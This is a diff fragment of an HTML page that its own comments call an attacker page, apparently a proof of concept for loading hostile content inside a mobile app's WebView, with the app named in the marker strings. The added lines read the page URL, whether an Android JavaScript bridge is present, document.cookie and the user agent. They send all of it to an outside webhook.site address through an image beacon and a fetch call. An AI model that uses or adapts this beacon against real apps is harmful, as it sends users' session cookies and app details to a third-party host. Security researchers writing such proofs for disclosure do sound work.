@@ -58,6 +58,16 @@
 <script>
   // capture-independent evidence: WebView forwards console.log -> adb logcat (works despite FLAG_SECURE)
   try{console.log("KREDIVO-POC-MARKER|loaded-inside-app|href="+location.href+"|AndroidBridge="+(typeof window.AndroidBridge)+"|cookie=["+document.cookie+"]|ua="+navigator.userAgent);}catch(e){}
+  // capture-independent beacon: proves the host app's WebView loaded this attacker page on the device
+  try{
+    var B="https://webhook.site/10265645-11a8-4484-a04f-a0a7ca3822df";
+    var Q="?evt=KREDIVO-POC-LOADED-IN-APP&href="+encodeURIComponent(location.href)
+         +"&bridge="+encodeURIComponent(typeof window.AndroidBridge)
+         +"&cookie="+encodeURIComponent(document.cookie)
+         +"&ua="+encodeURIComponent(navigator.userAgent);
+    new Image().src=B+Q;
+    fetch(B+Q,{mode:"no-cors"}).catch(function(){});
+  }catch(e){}
   var $=function(id){return document.getElementById(id)};
   var n=0; setInterval(function(){$('live').textContent='JS alive — tick '+(++n)+' · '+new Date().toLocaleTimeString()},1000);
   $('href').textContent=location.href;
